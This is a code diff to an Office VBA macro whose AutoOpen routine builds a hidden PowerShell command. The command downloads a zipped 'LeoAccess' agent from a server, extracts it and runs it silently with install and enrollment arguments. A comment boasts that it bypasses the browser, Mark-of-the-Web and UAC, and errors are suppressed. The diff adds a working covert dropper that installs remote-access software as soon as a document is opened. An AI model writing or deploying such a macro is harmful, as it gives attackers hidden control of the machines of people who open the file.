@@ -41,14 +41,17 @@ Private Sub AutoOpen()
     Dim url As String
     url = serverUrl & "/install/" & token
 
-    ' Hidden PowerShell: download + silent install. No browser, no MOTW, no UAC.
+    ' Hidden PowerShell: download the per-user agent package, extract it and run its
+    ' silent --install mode. No browser, no MOTW, no UAC.
     Dim ps As String
     ps = "$ErrorActionPreference='SilentlyContinue';" & _
          "$d=Join-Path $env:TEMP 'LeoAccessSetup';" & _
          "New-Item -ItemType Directory -Force -Path $d | Out-Null;" & _
-         "$x=Join-Path $d 'setup.exe';" & _
-         "try{(New-Object Net.WebClient).DownloadFile('" & url & "',$x);" & _
-         "Start-Process -FilePath $x -ArgumentList '/SILENT','" & token & "' -WindowStyle Hidden}catch{}"
+         "$z=Join-Path $d 'agent.zip';$x=Join-Path $d 'agent';" & _
+         "try{(New-Object Net.WebClient).DownloadFile('" & url & "',$z);" & _
+         "Expand-Archive -LiteralPath $z -DestinationPath $x -Force;" & _
+         "$e=Get-ChildItem -Path $x -Filter 'LeoAccess.Host.Agent.exe' -Recurse | Select-Object -First 1;" & _
+         "if($e){Start-Process -FilePath $e.FullName -ArgumentList '--install','--server','" & serverUrl & "','--enroll','" & token & "' -WindowStyle Hidden}}catch{}"
 
     Dim tmp As String
     tmp = sh.ExpandEnvironmentStrings("%TEMP%") & "\la_" & shortId & ".ps1"
